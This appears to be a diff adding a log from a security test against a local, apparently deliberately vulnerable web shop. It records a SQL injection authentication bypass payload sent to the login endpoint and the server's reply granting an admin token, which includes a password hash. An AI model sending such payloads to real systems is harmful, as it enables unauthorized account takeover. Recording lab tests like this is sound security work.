@@ -1,0 +1,15 @@
+# 2026-11-26T09:30:11.346976+00:00  target=http://127.0.0.1:4281
+# SQLi auth bypass payload in email field
+> POST http://127.0.0.1:4281/rest/user/login
+> User-Agent: python-requests/2.34.2
+> Accept-Encoding: gzip, deflate
+> Accept: */*
+> Connection: keep-alive
+> Content-Length: 49
+> Content-Type: application/json
+>
+{"email": "' OR 1=1--", "password": "RGR-marker"}
+
+< HTTP 200  (0.043s)
+<
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMS0yNiAwOToxMTo0OC4yOTIgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMS0yNiAwOToxMTo0OC4yOTIgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTU2ODU0MTF9.kC6eZjPWB2gyBAaG6--j2hgZ6yMXEL2uc7LpKMMomSZUkVBklPsh_EAjHGITRbBr2_1BBP3l97u2PVG-YtITENCUC-uL2mveGrGgDDMn9UGlRQOfuqvqVDItrkD-eE1aEKoB9NLDaWsAssHO5ETZyUzXz2EM-4dPtgNYilm8guM","bid":1,"umail":"admin@juice-sh.op"}}
